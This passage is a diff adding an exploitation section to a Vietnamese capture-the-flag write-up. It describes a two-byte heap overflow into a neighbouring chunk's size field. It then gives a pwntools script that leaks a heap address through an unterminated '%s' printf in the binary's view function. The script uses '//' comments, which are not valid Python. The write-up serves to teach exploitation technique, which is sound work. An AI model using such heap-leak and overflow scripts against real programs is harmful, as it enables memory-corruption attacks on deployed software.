@@ -42,3 +42,33 @@ Vốn `manufacture` chỉ có kích thước 0x18 nhưng có thêm 2 BYTES chunk
 
 Lúc này lệnh `read()` sẽ cho phép ghi đè vượt khỏi `manufacture` tạo ra lỗ hổng Heap overflow. 2 BYTES ghi đè tràn xuống, thay đổi được chunk size.
 
+# EXPLOIT
+
+## Leak Heap
+
+Đầu tiên leak Heap bằng cách nối chuỗi đến con trỏ `Description`.
+
+<img width="787" height="505" alt="image" src="https://github.com/user-attachments/assets/b289215a-9974-4d15-bcf4-dd946b11737c" />
+
+Hàm `view()` có lệnh `printf()` với format là `%s`- in đến khi gặp NULL BYTE. Vì thế chỉ cần nhập full BYTE không NULL là nối được chuỗi leak Heap.
+
+<img width="892" height="237" alt="Screenshot 2026-12-16 181810" src="https://github.com/user-attachments/assets/b0ff5b44-6217-4aa6-a73d-be2c3ca2acfb" />
+
+- script:
+```py
+for i in range(9):    //tạo dư tài khoản tí nữa khai thác
+    p.sendlineafter(b'choice:',b'1')
+    p.sendlineafter(b'Index:',str(i).encode())
+    p.sendafter(b'name:',str(i).encode()*0x20)
+    p.sendlineafter(b'price:',str(0x10101010).encode())
+    p.sendlineafter(b'score:',str(0x10101010).encode())
+    p.sendafter(b'description:',b'A'*0x100)
+    p.sendafter(b'manufacturer:',b'B'*0x18)
+
+p.sendlineafter(b'choice:',b'2')          //view()
+p.sendlineafter(b'Index:',str(0).encode())
+p.recvuntil(b'\x10'*8)
+heap_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('heap_leak: '+hex(heap_leak))
+```
+
